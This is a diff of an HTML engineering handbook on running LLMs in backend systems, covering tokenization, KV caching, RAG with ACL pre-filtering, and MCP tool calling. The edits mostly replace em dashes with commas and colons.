@@ -161,7 +161,7 @@ hr { border: none; border-top: 1px solid var(--border); margin: 14px 0; }
 <tr><td><strong>NVMe Disk / Swap Store</strong></td><td><strong>Hybrid RAG (BM25 + Vectors)</strong></td><td>Cold, high-capacity external storage paged into the context window on demand via lexical + semantic search and RRF reranking.</td></tr>
 <tr><td><strong>POSIX Syscalls &amp; <code>ioctl</code></strong></td><td><strong>Tool Calling &amp; MCP (<code>stdio</code> / HTTP)</strong></td><td>Typed JSON-RPC 2.0 contracts (<code>tools/call</code>, <code>resources/read</code>). The model emits a request struct; user-space Go/Python code executes it.</td></tr>
 <tr><td><strong>Kernel Scheduler &amp; Runqueue</strong></td><td><strong>Agent Harness &amp; Orchestrator</strong></td><td>User-space <code>while</code> loop (<code>mini-agent-cli</code>, <code>svc-adk-orchestrator-go</code>) managing step budgets, retries, concurrency, and memory compaction.</td></tr>
-<tr><td><strong><code>Landlock</code> / <code>Seatbelt</code> / <code>seccomp</code></strong></td><td><strong>Code-Level Guardrails</strong></td><td>Path sandboxes, command allowlists, HMAC policy tokens, and idempotency keys enforced in Go/Python—never inside prompts.</td></tr>
+<tr><td><strong><code>Landlock</code> / <code>Seatbelt</code> / <code>seccomp</code></strong></td><td><strong>Code-Level Guardrails</strong></td><td>Path sandboxes, command allowlists, HMAC policy tokens, and idempotency keys enforced in Go/Python, never inside prompts.</td></tr>
 <tr><td><strong>Hardware Interrupts &amp; <code>SIGTERM</code></strong></td><td><strong>SSE Streams, <code>context.WithCancel</code>, HITL</strong></td><td>Non-blocking token streaming, deadline propagation, and Human-in-the-Loop breakpoints before destructive mutations.</td></tr>
 </tbody></table>
 <h3>1.2 Architecture of a Single Agent Turn</h3>
@@ -197,9 +197,9 @@ hr { border: none; border-top: 1px solid var(--border); margin: 14px 0; }
 <blockquote>WARNING: <strong>The Statelessness Illusion.</strong> Because conversational chat APIs look like stateful sessions, engineers frequently overlook payload growth. On turn 10 of an agent loop, your request payload carries the system prompt, all tool definitions, turns 1–9, and every file or log snippet returned by previous tools. Without active context budgeting, latency and cost scale quadratically across the conversation.</blockquote>
 <hr />
 <h2>Chapter 2: Tokenization: The Wire Encoding of Thought</h2>
-<p>Before a single matrix multiplication runs, your UTF-8 string is converted into a 1D array of 32-bit integers called <strong>token IDs</strong>. Everything weird about LLM behavior—why models struggle to count letters, why minified JSON costs more than English prose, why a trailing space alters completion probabilities—originates in the tokenizer.</p>
+<p>Before a single matrix multiplication runs, your UTF-8 string is converted into a 1D array of 32-bit integers called <strong>token IDs</strong>. Everything weird about LLM behavior, why models struggle to count letters, why minified JSON costs more than English prose, why a trailing space alters completion probabilities, originates in the tokenizer.</p>
 <h3>2.1 How BPE and SentencePiece Build the Vocabulary</h3>
-<p>Modern foundation models use subword tokenization—primarily <strong>Byte-Pair Encoding (BPE)</strong> (used in GPT, Qwen, Llama 3+, and byte-level BPE variants) or <strong>SentencePiece Unigram/BPE</strong> (used in Gemma and Gemini model families).</p>
+<p>Modern foundation models use subword tokenization, primarily <strong>Byte-Pair Encoding (BPE)</strong> (used in GPT, Qwen, Llama 3+, and byte-level BPE variants) or <strong>SentencePiece Unigram/BPE</strong> (used in Gemma and Gemini model families).</p>
 <p>The training algorithm for BPE is simple greedy compression:</p>
 <ul>
 <li>1. Start with a base vocabulary of all 256 raw byte values (<code>0x00</code> through <code>0xFF</code>), plus special control tokens (<code>&lt;bos&gt;</code>, <code>&lt;eos&gt;</code>, <code>&lt;start_of_turn&gt;</code>).</li>
@@ -232,7 +232,7 @@ hr { border: none; border-top: 1px solid var(--border); margin: 14px 0; }
 <tr><td><strong>UUIDs / Hex Hashes / Base64</strong></td><td>~1.5 – 2.0 bytes</td><td>~5,500 tokens</td><td>High entropy prevents multi-character merges; digits split into 1–3 digit chunks.</td></tr>
 <tr><td><strong>CJK / Emoji / UTF-8 Heavy</strong></td><td>~1.2 – 2.2 bytes</td><td>~5,000+ tokens</td><td>Multi-byte UTF-8 characters may expand to 2–3 byte-fallback tokens each.</td></tr>
 </tbody></table>
-<blockquote>CAVEAT: <strong>The 4-Char Heuristic Kills Budgets on Stack Traces and UUIDs.</strong> A 16 KB Kubernetes event dump packed with pod hashes (<code>web-7d9c8f6b4d-x92kp</code>), timestamps, and escaped JSON can easily exceed 7,500 tokens—nearly double what a naive <code>len(s) / 4</code> estimate predicts.</blockquote>
+<blockquote>CAVEAT: <strong>The 4-Char Heuristic Kills Budgets on Stack Traces and UUIDs.</strong> A 16 KB Kubernetes event dump packed with pod hashes (<code>web-7d9c8f6b4d-x92kp</code>), timestamps, and escaped JSON can easily exceed 7,500 tokens, nearly double what a naive <code>len(s) / 4</code> estimate predicts.</blockquote>
 <h3>2.4 Token-Boundary Bugs in Prompt Engineering &amp; RAG</h3>
 <p>Naive byte or character slicing creates subtle production bugs:</p>
 <ul>
@@ -332,10 +332,10 @@ V: [0][1][2][3]           V:    [ 0 ]               V:  [0]      [1]
 4x KV Cache Size          1x KV Cache Size          2x KV Cache Size
 Best quality,             Smallest cache,           Near-MHA quality,
 worst HBM bandwidth.      slight quality drop.      fraction of KV HBM!</code></pre></div>
-<p>Every generation step must stream <strong>all</strong> past <code class="formula-inline">K</code> and <code class="formula-inline">V</code> vectors from High Bandwidth Memory (HBM) into GPU SRAM. With MHA, 32 Query heads require 32 separate Key and Value tensors per token. With <strong>Grouped-Query Attention (GQA)</strong>—used across modern models including Gemma 4, Qwen 2.5, and frontier architectures—groups of 4 or 8 Query heads share a single Key/Value head. That cuts KV cache size and KV memory-read traffic by <strong>4x to 8x</strong> with negligible accuracy loss.</p>
+<p>Every generation step must stream <strong>all</strong> past <code class="formula-inline">K</code> and <code class="formula-inline">V</code> vectors from High Bandwidth Memory (HBM) into GPU SRAM. With MHA, 32 Query heads require 32 separate Key and Value tensors per token. With <strong>Grouped-Query Attention (GQA)</strong>, used across modern models including Gemma 4, Qwen 2.5, and frontier architectures, groups of 4 or 8 Query heads share a single Key/Value head. That cuts KV cache size and KV memory-read traffic by <strong>4x to 8x</strong> with negligible accuracy loss.</p>
 <blockquote>NOTE: <strong>GQA Directly Controls Serving Concurrency.</strong> When evaluating open-weight models for self-hosting (e.g., <code>gemma-4</code> or <code>qwen2.5</code> on vLLM), always check <code>num_key_value_heads</code> in <code>config.json</code>, not just total parameter count. A 27B model with <code>num_key_value_heads=8</code> supports dramatically higher concurrent batch sizes at 64k context than an older MHA model of half the parameter count.</blockquote>
 <h3>3.4 The <code class="formula-inline">O(N^2)</code> Bottleneck and FlashAttention Tiling</h3>
-<p>Looking at the equation <code class="formula-inline">softmax(QK^T / sqrt(d_k))V</code>: if sequence length <code class="formula-inline">N = 100{,}000</code> tokens, naively materializing the <code class="formula-inline">N × N</code> score matrix per head per layer requires <code class="formula-inline">10^{10}</code> floats per head—tens of gigabytes of HBM traffic just for temporary intermediates!</p>
+<p>Looking at the equation <code class="formula-inline">softmax(QK^T / sqrt(d_k))V</code>: if sequence length <code class="formula-inline">N = 100{,}000</code> tokens, naively materializing the <code class="formula-inline">N × N</code> score matrix per head per layer requires <code class="formula-inline">10^{10}</code> floats per head, tens of gigabytes of HBM traffic just for temporary intermediates!</p>
 <p><strong>FlashAttention</strong> solves this without changing the mathematical output by a single bit. Just as a C/HPC engineer tiles a matrix multiply to fit inside CPU L1/L2 cache, FlashAttention:</p>
 <ul>
 <li>1. Loads small tiles of <code class="formula-inline">Q</code>, <code class="formula-inline">K</code>, and <code class="formula-inline">V</code> from slow HBM into ultra-fast on-chip GPU SRAM.</li>
@@ -346,7 +346,7 @@ worst HBM bandwidth.      slight quality drop.      fraction of KV HBM!</code></
 <blockquote>WARNING: <strong>FlashAttention Fixes Memory, Not Quadratic Compute.</strong> Even with FlashAttention enabled, doubling your prompt from 50k tokens to 100k tokens roughly quadruples the attention FLOPs during prefill. Long-context inputs still pay a real TTFT penalty.</blockquote>
 <hr />
 <h2>Chapter 4: The KV Cache &amp; Prefix Caching: Memory Layout of Inference</h2>
-<p>If you skip caching Keys and Values during autoregressive generation, generating a 1,000-token response forces the engine to recompute <code class="formula-inline">K</code> and <code class="formula-inline">V</code> projections for all previous tokens at every single step—turning total decode work into <code class="formula-inline">O(N^2)</code> FLOPs.</p>
+<p>If you skip caching Keys and Values during autoregressive generation, generating a 1,000-token response forces the engine to recompute <code class="formula-inline">K</code> and <code class="formula-inline">V</code> projections for all previous tokens at every single step, turning total decode work into <code class="formula-inline">O(N^2)</code> FLOPs.</p>
 <p>The <strong>KV Cache</strong> eliminates that redundant projection work. At step <code class="formula-inline">t</code>:</p>
 <ul>
 <li>1. Compute <code class="formula-inline">q_t, k_t, v_t</code> <strong>only</strong> for the newly generated token <code class="formula-inline">t</code>.</li>
@@ -372,7 +372,7 @@ worst HBM bandwidth.      slight quality drop.      fraction of KV HBM!</code></
 <tr><td><strong>32,768 tokens</strong></td><td>~11.8 GB</td><td>~188 GB</td><td>~753 GB (Multi-GPU)</td></tr>
 <tr><td><strong>131,072 tokens</strong></td><td>~47.1 GB</td><td>~753 GB</td><td>~3.01 TB (Cluster)</td></tr>
 </tbody></table>
-<p>Even with a 27B model whose quantized weights fit inside 16–20 GB, <strong>a single 128k-token request demands 47 GB of HBM just for its KV cache</strong>—more than twice the size of the model weights themselves.</p>
+<p>Even with a 27B model whose quantized weights fit inside 16–20 GB, <strong>a single 128k-token request demands 47 GB of HBM just for its KV cache</strong>, more than twice the size of the model weights themselves.</p>
 <h3>4.2 PagedAttention: Virtual Memory for HBM</h3>
 <p>Early inference servers pre-allocated a contiguous tensor of size <code>max_model_len</code> per request. If <code>max_model_len = 32768</code> and a request used only 800 tokens, <strong>97.5% of that allocated HBM sat wasted</strong> (internal fragmentation), capping batch concurrency to single digits.</p>
 <p><strong>PagedAttention</strong> (pioneered by vLLM) applies Linux virtual memory paging directly to KV cache management:</p>
@@ -422,7 +422,7 @@ worst HBM bandwidth.      slight quality drop.      fraction of KV HBM!</code></
 <h3>5.2 Continuous Batching and Chunked Prefill</h3>
 <p>Production serving engines (vLLM, SGLang, Vertex AI serving stacks) rely on two scheduling techniques that mirror OS preemptive multitasking:</p>
 <ul>
-<li>1. <strong>Continuous (Iteration-Level) Batching:</strong> Instead of waiting for every request in a batch of 32 to hit <code>EOS</code> (static batching—where a 20-token reply waits behind a 2,000-token essay), the scheduler re-evaluates the batch on <strong>every single decode step</strong>. Finished requests exit immediately; waiting requests take their slot on the next tick.</li>
+<li>1. <strong>Continuous (Iteration-Level) Batching:</strong> Instead of waiting for every request in a batch of 32 to hit <code>EOS</code> (static batching, where a 20-token reply waits behind a 2,000-token essay), the scheduler re-evaluates the batch on <strong>every single decode step</strong>. Finished requests exit immediately; waiting requests take their slot on the next tick.</li>
 <li>2. <strong>Chunked Prefill:</strong> Without chunking, a newly arrived 64k-token prefill request hogs the Tensor Cores for 1–3 seconds, freezing all currently streaming decode users (a classic head-of-line blocking stall). Chunked prefill slices that 64k prompt into 512- or 2,048-token prefill chunks and interleaves them with active decode steps, keeping p99 Inter-Token Latency smooth.</li>
 </ul>
 <h3>5.3 Real-World Lesson: Cold-Start Timeouts in Local Inference</h3>
@@ -597,7 +597,7 @@ worst HBM bandwidth.      slight quality drop.      fraction of KV HBM!</code></
 <li><strong>FP8 (1 byte/weight):</strong> Halves memory and doubles memory-bandwidth decode throughput with near-zero quality degradation on modern Hopper/Blackwell GPUs.</li>
 <li><strong>INT4 / <code>Q4_K_M</code> (~0.55 bytes/weight including block scale headers):</strong> Stores small blocks of 32 weights using a shared FP16 scale factor + 4-bit integers. Cuts a 7B model from 14 GB (FP16) down to ~4.3 GB, fitting inside a standard laptop&#x27;s RAM.</li>
 </ul>
-<p>The trade-off is asymmetric: <strong>quantizing a huge model (e.g., 27B/70B to INT4) preserves far more reasoning capability than running a tiny model (0.5B) at full FP16</strong>, at the same memory footprint. However, once a model drops below 1B parameters (<code>smollm2:135m</code>, <code>qwen2.5:0.5b</code>), INT4 quantization removes the tiny remaining capacity margin—making structured output validation mandatory in your host code.</p>
+<p>The trade-off is asymmetric: <strong>quantizing a huge model (e.g., 27B/70B to INT4) preserves far more reasoning capability than running a tiny model (0.5B) at full FP16</strong>, at the same memory footprint. However, once a model drops below 1B parameters (<code>smollm2:135m</code>, <code>qwen2.5:0.5b</code>), INT4 quantization removes the tiny remaining capacity margin, making structured output validation mandatory in your host code.</p>
 <h3>6.3 Unified Python Client Across Local Ollama and Cloud <code>google-genai</code></h3>
 <p>Below is a clean, unified Python wrapper supporting live <code>gemini-3.5-flash</code> / <code>gemini-3.1-pro-preview</code> / <code>gemma-4</code> via <code>google-genai</code> alongside local Ollama models (<code>smollm2:135m</code>, <code>qwen2.5:0.5b</code>), capturing latency and token counts consistently:</p>
 <div class="code-wrap"><button class="copy-btn" onclick="copyCode(this)">Copy</button><pre class="lang-python"><code><span class="syn-kw">from</span> __future__ <span class="syn-kw">import</span> annotations
@@ -705,7 +705,7 @@ worst HBM bandwidth.      slight quality drop.      fraction of KV HBM!</code></
 <hr />
 <h2>Chapter 7: Cascade Routing: Cost, Latency, and Reliability Engineering</h2>
 <p>Sending a routine health-check classifier or PII scrubber to <code>gemini-3.1-pro-preview</code> is the GenAI equivalent of running <code>SELECT status FROM health</code> on a distributed analytical warehouse instead of checking an in-memory map.</p>
-<p><strong>Cascade Routing</strong> solves this by placing progressively stronger—and progressively more expensive—tiers behind deterministic code gates. Each tier handles everything it can <strong>verify</strong> in code, and promotes only the hard tail upward.</p>
+<p><strong>Cascade Routing</strong> solves this by placing progressively stronger, and progressively more expensive, tiers behind deterministic code gates. Each tier handles everything it can <strong>verify</strong> in code, and promotes only the hard tail upward.</p>
 <h3>7.1 The 4-Tier Cascade Architecture</h3>
 <div class="code-wrap"><button class="copy-btn" onclick="copyCode(this)">Copy</button><pre class="lang-text"><code>Incoming Request
        |
@@ -746,7 +746,7 @@ worst HBM bandwidth.      slight quality drop.      fraction of KV HBM!</code></
 <h3>7.3 Unit Economics Math: 100k Requests/Day</h3>
 <p>Suppose your platform handles <strong>100,000 triage/assistant requests per day</strong>, averaging 3,000 input tokens and 400 output tokens:</p>
 <ul>
-<li><strong>Naive Architecture (100% Frontier <code>Pro</code>):</strong> All 100,000 requests pay frontier rates and frontier TTFT—including trivial &quot;ping&quot;, duplicate log classifications, and simple doc lookups.</li>
+<li><strong>Naive Architecture (100% Frontier <code>Pro</code>):</strong> All 100,000 requests pay frontier rates and frontier TTFT, including trivial &quot;ping&quot;, duplicate log classifications, and simple doc lookups.</li>
 <li><strong>Cascaded Architecture (20% Tier 0 cache/regex, 45% Tier 1 <code>gemma-4</code> / <code>qwen2.5:0.5b</code>, 28% Tier 2 <code>gemini-3.5-flash</code>, 7% Tier 3 <code>gemini-3.1-pro-preview</code>):</strong></li>
 <li><strong>65%</strong> of traffic never touches a commercial cloud token meter.</li>
 <li>Only <strong>7%</strong> pays frontier reasoning costs.</li>
@@ -1057,21 +1057,21 @@ Offset N (Volatile Tail - Only This Portion Pays Full Prefill Cost)</code></pre>
 <li>1. <strong>Zero Implicit State:</strong> Treat every inference call as stateless; manage session memory, policy checks, and idempotency keys explicitly in your host runtime.</li>
 <li>2. <strong>Conservative Token Accounting:</strong> Never assume <code>len(text) / 4</code> for JSON, logs, or hashes; enforce byte-safe and token-bounded limits on every file read and tool output.</li>
 <li>3. <strong>Cache-Aligned Prefixes:</strong> Place immutable system prompts and deterministically sorted tool JSON schemas at offset <code>0</code>; push timestamps, trace IDs, and retrieved RAG chunks to the volatile tail.</li>
-<li>4. <strong>Split Network Timeouts:</strong> Separate TCP dial, cold-start header wait (<code>ResponseHeaderTimeout</code>), and streaming per-chunk deadlines—never wrap a streaming endpoint in Go&#x27;s <code>http.Client.Timeout</code>.</li>
+<li>4. <strong>Split Network Timeouts:</strong> Separate TCP dial, cold-start header wait (<code>ResponseHeaderTimeout</code>), and streaming per-chunk deadlines, never wrap a streaming endpoint in Go&#x27;s <code>http.Client.Timeout</code>.</li>
 <li>5. <strong>Startup Model Warm-Up:</strong> Send a lightweight <code>keep_alive</code> warm-up request during Kubernetes readiness probes for local Ollama or self-hosted GPU containers.</li>
 <li>6. <strong>Observability Over TTFT and Decode:</strong> Instrument TTFT, Inter-Token Latency, input/output token counts, and prefix-cache hit rates separately inside OpenTelemetry spans.</li>
 <li>7. <strong>DAG Cascade Routing:</strong> Put deterministic rules and tiny edge models (<code>smollm2:135m</code>, <code>qwen2.5:0.5b</code>, <code>gemma-4</code>) in front of <code>gemini-3.5-flash</code> and <code>gemini-3.1-pro-preview</code>, escalating strictly on code-verified signals.</li>
-<li>8. <strong>Code-Level Guardrails:</strong> Validate JSON schemas, path boundaries, HMAC policy tokens, and command allowlists in Go/Python—never trust prompt instructions for security.</li>
+<li>8. <strong>Code-Level Guardrails:</strong> Validate JSON schemas, path boundaries, HMAC policy tokens, and command allowlists in Go/Python, never trust prompt instructions for security.</li>
 <li>9. <strong>Atomic History Compaction:</strong> Evict conversation history in complete <code>(user -&gt; tool_call -&gt; tool_response)</code> groups so provider message validators never reject orphaned tool frames.</li>
 <li>10. <strong>Pin Models via Environment + Golden Evals:</strong> Keep model identifiers (<code>gemini-3.5-flash</code>, <code>gemini-3.1-pro-preview</code>, <code>gemma-4</code>) configurable via environment variables backed by deterministic regression tests.</li>
 </ul>
 <div id="vol-2" class="vol-banner"><div class="vnum">Volume II</div><h1>RAG in Plain English, Hybrid Search &amp; Data Pipelines</h1><p>Source: vol2_rag.md</p></div>
-<h1 class="chapter-break">GenAI Engineering for Backend Engineers — Volume 2</h1>
+<h1 class="chapter-break">GenAI Engineering for Backend Engineers: Volume 2</h1>
 <h2>Retrieval-Augmented Generation (RAG), Hybrid Search, and Grounded Systems</h2>
-<blockquote><strong>Scope:</strong> A practical engineering handbook mapping RAG primitives directly to databases, indexes, ACLs, and RPC pipelines—with production code from [<code>svc-rag-python/</code>](../svc-rag-python/README.md) and PostgreSQL/<code>pgvector</code>.</blockquote>
+<blockquote><strong>Scope:</strong> A practical engineering handbook mapping RAG primitives directly to databases, indexes, ACLs, and RPC pipelines, with production code from [<code>svc-rag-python/</code>](../svc-rag-python/README.md) and PostgreSQL/<code>pgvector</code>.</blockquote>
 <hr />
 <h2>Executive Mental Model</h2>
-<p>An LLM is a <strong>stateless CPU</strong> with frozen weights and a bounded <strong>L1 cache</strong> (its context window). It has no access to your internal incident runbooks or recent schema changes unless you send them in the request payload—and when facts are missing, it predicts plausible tokens anyway.</p>
+<p>An LLM is a <strong>stateless CPU</strong> with frozen weights and a bounded <strong>L1 cache</strong> (its context window). It has no access to your internal incident runbooks or recent schema changes unless you send them in the request payload, and when facts are missing, it predicts plausible tokens anyway.</p>
 <p><strong>RAG</strong> applies a standard backend pattern: <strong>query an authorized search index first, then pass the matching records to the response formatter.</strong></p>
 <table><thead><tr><th>Backend Primitive</th><th>RAG Equivalent</th><th>Implementation in <code>svc-rag-python/</code></th></tr></thead><tbody>
 <tr><td>ETL &amp; Schema Normalization</td><td>Structure-aware Markdown chunking</td><td><code>chunk_markdown()</code> (<code>app/chunker.py</code>)</td></tr>
@@ -1102,10 +1102,10 @@ READ PATH (/rag/search &amp; /rag/answer)
      +--&gt; [Step 4: Ground &amp; Cite]
              Inject [1]..[n] chunks -&gt; Closed-world prompt -&gt; Verify citations</code></pre></div>
 <ul>
-<li>1. <strong>Step 1 — Chunk &amp; Index:</strong> Split large docs along logical headings into self-contained <code>DocumentChunk</code> records, attach <code>doc_id</code>, <code>service</code>, <code>industry</code>, and <code>acl_group</code>, compute dense embeddings, and update the lexical index.</li>
-<li>2. <strong>Step 2 — Pre-Filter by ACL:</strong> Restrict the search space to rows the caller is authorized to read <em>before</em> running similarity math.</li>
-<li>3. <strong>Step 3 — Retrieve, Fuse &amp; Rerank:</strong> Run dense vector search (synonyms/intent) and BM25 lexical search (exact error codes/keys) in parallel, merge ranks with <strong>Reciprocal Rank Fusion (RRF)</strong>, and rerank the top candidates down to 4–6 chunks.</li>
-<li>4. <strong>Step 4 — Ground &amp; Cite:</strong> Pass only those top chunks into the LLM prompt with <code>[1]..[n]</code> labels, require inline citations or explicit abstention, and verify citation bounds in application code.</li>
+<li>1. <strong>Step 1: Chunk &amp; Index:</strong> Split large docs along logical headings into self-contained <code>DocumentChunk</code> records, attach <code>doc_id</code>, <code>service</code>, <code>industry</code>, and <code>acl_group</code>, compute dense embeddings, and update the lexical index.</li>
+<li>2. <strong>Step 2: Pre-Filter by ACL:</strong> Restrict the search space to rows the caller is authorized to read <em>before</em> running similarity math.</li>
+<li>3. <strong>Step 3: Retrieve, Fuse &amp; Rerank:</strong> Run dense vector search (synonyms/intent) and BM25 lexical search (exact error codes/keys) in parallel, merge ranks with <strong>Reciprocal Rank Fusion (RRF)</strong>, and rerank the top candidates down to 4–6 chunks.</li>
+<li>4. <strong>Step 4: Ground &amp; Cite:</strong> Pass only those top chunks into the LLM prompt with <code>[1]..[n]</code> labels, require inline citations or explicit abstention, and verify citation bounds in application code.</li>
 </ul>
 <p>In [<code>svc-adk-orchestrator-go/internal/agents/graph.go</code>](../svc-adk-orchestrator-go/internal/agents/graph.go), the Go orchestrator treats retrieval as an explicit RPC hop: <code>POST /router/classify</code> (Gemma intent/PII check) <code class="formula-inline">→</code> <code>POST /rag/search</code> (<code>svc-rag-python</code>, port <code>8001</code>) <code class="formula-inline">→</code> <code>POST /mcp</code> (<code>svc-mcp-go</code>, port <code>8002</code>).</p>
 <blockquote>NOTE: <strong>RAG is a search-engineering problem first, and an LLM problem second.</strong> If retrieval drops a critical threshold or fetches an outdated runbook, no prompt tweak can save the final answer.</blockquote>
@@ -1201,7 +1201,7 @@ Structure-Aware Split (svc-rag-python/app/chunker.py)
 <h3>Key Design Choices</h3>
 <ul>
 <li><strong>Heading Fences (<code>#{1,3}\s+</code>)</strong>: Prevents two unrelated sections from sharing a chunk.</li>
-<li><strong>Paragraph Packing (<code>max_chars=520</code>)</strong>: ~100–130 tokens per chunk—tight enough for sharp embeddings, small enough to fit 4–6 hits inside a lean prompt.</li>
+<li><strong>Paragraph Packing (<code>max_chars=520</code>)</strong>: ~100–130 tokens per chunk, tight enough for sharp embeddings, small enough to fit 4–6 hits inside a lean prompt.</li>
 <li><strong>Heading Context Prefix (<code>f&quot;[{heading}] {buffer}&quot;</code>)</strong>: When a long section splits into parts 1 and 2, every chunk still carries its section title for both vector and BM25 matching.</li>
 <li><strong>Content-Addressed IDs (<code>sha256(... )[:10]</code>)</strong>: Deterministic <code>chunk_id</code>s enable idempotent upserts and diff-based re-indexing.</li>
 </ul>
@@ -1430,7 +1430,7 @@ fused <span class="syn-kw">AS</span> (
 <span class="syn-kw">ORDER</span> <span class="syn-kw">BY</span> f.rrf_score <span class="syn-kw">DESC</span>
 <span class="syn-kw">LIMIT</span> <span class="syn-num">20</span>;</code></pre></div>
 <blockquote>NOTE: <strong>Why <code>k = 60</code>?</strong> A tiny <code>k</code> (like <code>k = 1</code>) creates a steep drop (<code>1/2 = 0.50</code> vs <code>1/6 = 0.17</code>) where one noisy rank-1 outlier overwhelms everything. <code>k = 60</code> flattens the curve (<code>1/61</code> vs <code>1/65</code>), rewarding consensus across both retrievers. Also notice what happens when a query has <strong>zero</strong> exact lexical matches (a pure paraphrase query): <code>bm25_ranks</code> omits or scores those chunks <code>0.0</code>, while <code>vector_ranks</code> still preserves full recall through <code>all_ids = set(vector_ranks) | set(bm25_ranks)</code>.</blockquote>
-<p>Wait—look closely at one subtlety in <code>HybridRAGStore.search()</code> (<code>svc-rag-python/app/hybrid_rag.py</code>): because <code>bm25_ordered</code> ranks <em>all</em> authorized candidates (even those with <code>bm25_score == 0.0</code>), a chunk with <code>0.0</code> lexical overlap still receives a tail rank in <code>bm25_ranks</code>. In a large PostgreSQL corpus where <code>lexical_candidates</code> uses <code>WHERE content_tsv @@ websearch_to_tsquery(...)</code> and <code>LIMIT 40</code>, zero-match rows are excluded from <code>lexical_candidates</code> completely—which is why the SQL CTE uses <code>FULL OUTER JOIN</code> and <code>COALESCE(..., 0.0)</code> so non-matching lexical rows contribute <code>0.0</code> rather than a spurious rank!</p>
+<p>Wait, look closely at one subtlety in <code>HybridRAGStore.search()</code> (<code>svc-rag-python/app/hybrid_rag.py</code>): because <code>bm25_ordered</code> ranks <em>all</em> authorized candidates (even those with <code>bm25_score == 0.0</code>), a chunk with <code>0.0</code> lexical overlap still receives a tail rank in <code>bm25_ranks</code>. In a large PostgreSQL corpus where <code>lexical_candidates</code> uses <code>WHERE content_tsv @@ websearch_to_tsquery(...)</code> and <code>LIMIT 40</code>, zero-match rows are excluded from <code>lexical_candidates</code> completely, which is why the SQL CTE uses <code>FULL OUTER JOIN</code> and <code>COALESCE(..., 0.0)</code> so non-matching lexical rows contribute <code>0.0</code> rather than a spurious rank!</p>
 <hr />
 <h2>7. ACL Pre-Filtering: The Security Boundary</h2>
 <p>Authorization in RAG has one rule: <strong>filter by <code>acl_group</code> before top-<code class="formula-inline">k</code> retrieval and before reranking.</strong> Post-filtering (<code>SELECT top 5 -&gt; drop unauthorized rows in app</code>) fails in two ways:</p>
@@ -1595,11 +1595,11 @@ curl -s http://localhost:<span class="syn-num">8001</span>/rag/search \
 <li>2. <strong>Batch and version embeddings (<code>text-embedding-004</code>)</strong>, keeping an offline deterministic fallback for CI tests.</li>
 <li>3. <strong>Start with <code>pgvector</code> + <code>tsvector</code> in PostgreSQL</strong> for ACID joins and atomic <code>doc_id</code> replacement; scale to <code>AlloyDB</code> (ScaNN), <code>Qdrant</code>, <code>Milvus</code>, or <code>Vertex AI Vector Search</code> as RAM and QPS dictate.</li>
 <li>4. <strong>Combine dense cosine and BM25 lexical search</strong> via <code>reciprocal_rank_fusion(k=60)</code> so exact error codes and semantic paraphrases both rank.</li>
-<li>5. <strong>Enforce <code>acl_group</code> pre-filtering in SQL/code</strong> before similarity ranking or reranking—never in system prompts.</li>
+<li>5. <strong>Enforce <code>acl_group</code> pre-filtering in SQL/code</strong> before similarity ranking or reranking, never in system prompts.</li>
 <li>6. <strong>Use two-stage retrieval (<code>30–50</code> <code class="formula-inline">→</code> <code>4–6</code> reranked chunks)</strong>, require inline <code>[n]</code> citations, and return explicit abstentions when grounded evidence is absent.</li>
 </ul>
 <div id="vol-3" class="vol-banner"><div class="vnum">Volume III</div><h1>Tools, Function Calling, MCP &amp; Code-Level Guardrails</h1><p>Source: vol3_tools_mcp.md</p></div>
-<h1 class="chapter-break">GenAI Engineering for Backend Engineers — Volume 3: Tools, Function Calling, and the Model Context Protocol (MCP)</h1>
+<h1 class="chapter-break">GenAI Engineering for Backend Engineers: Volume 3: Tools, Function Calling, and the Model Context Protocol (MCP)</h1>
 <p><strong>Target Audience:</strong> Backend, Platform, SRE, and Security Engineers</p>
 <p><strong>Format:</strong> A4 Technical Reference &amp; Architecture Guide</p>
 <p><strong>Reference Services:</strong> <code>svc-mcp-go</code> (<code>:8002</code>), <code>svc-adk-orchestrator-go</code> (<code>:8000</code>), <code>.mcp.json</code></p>
@@ -1610,7 +1610,7 @@ curl -s http://localhost:<span class="syn-num">8001</span>/rag/search \
 <p>For a backend engineer, one invariant governs everything in this volume:</p>
 <blockquote><strong>The Model Never Executes Code.</strong></blockquote>
 <blockquote>An LLM is a stateless token predictor behind an HTTPS API. It cannot open a TCP socket, query Postgres, or invoke a Go function. It emits <strong>structured JSON</strong> asking <em>your host process</em> to run a named operation with specific arguments. Your host and backend servers retain 100% of execution authority, network access, and security enforcement.</blockquote>
-<blockquote>NOTE: <strong>Platform grounding:</strong> Every wire trace and Go snippet in this volume comes directly from this repository—<code>svc-mcp-go/internal/mcp/server.go</code>, <code>svc-mcp-go/cmd/mcp-server/main.go</code>, <code>svc-mcp-go/internal/mcp/server_test.go</code>, <code>svc-adk-orchestrator-go/internal/agents/graph.go</code>, and <code>.mcp.json</code>.</blockquote>
+<blockquote>NOTE: <strong>Platform grounding:</strong> Every wire trace and Go snippet in this volume comes directly from this repository, <code>svc-mcp-go/internal/mcp/server.go</code>, <code>svc-mcp-go/cmd/mcp-server/main.go</code>, <code>svc-mcp-go/internal/mcp/server_test.go</code>, <code>svc-adk-orchestrator-go/internal/agents/graph.go</code>, and <code>.mcp.json</code>.</blockquote>
 <h3>Chapter Roadmap</h3>
 <ul>
 <li>1. <strong>Function vs. Tool vs. MCP:</strong> Separating local business logic, schema-wrapped prompt declarations, and the wire protocol decoupling tool producers from AI hosts.</li>
@@ -1626,10 +1626,10 @@ curl -s http://localhost:<span class="syn-num">8001</span>/rag/search \
 <h3>Layer 1: The Function (Deterministic Business Logic)</h3>
 <p>A <strong>Function</strong> is plain Go, Python, or TypeScript code inside your process. It accepts typed inputs, enforces invariants, mutates state or calls downstream services, and returns a value or error. It has zero awareness of prompts or LLMs. You test it deterministically with <code>go test -race ./...</code> with no API keys.</p>
 <h3>Layer 2: The Tool (Function + JSON Schema Contract)</h3>
-<p>A <strong>Tool</strong> is a <strong>Function paired with a machine-readable contract</strong>—<code>name</code>, <code>description</code>, and JSON Schema <code>parameters</code>—injected into the LLM&#x27;s inference payload. The backend analogy is an <strong>HTTP handler paired with an OpenAPI 3.1 schema</strong>. When the model wants that operation executed, it emits a structured <code>functionCall</code> JSON object (<code>{&quot;name&quot;: &quot;query_service_telemetry&quot;, &quot;arguments&quot;: {&quot;service&quot;: &quot;payments-ledger&quot;}}</code>), which your host process dispatches to Layer 1.</p>
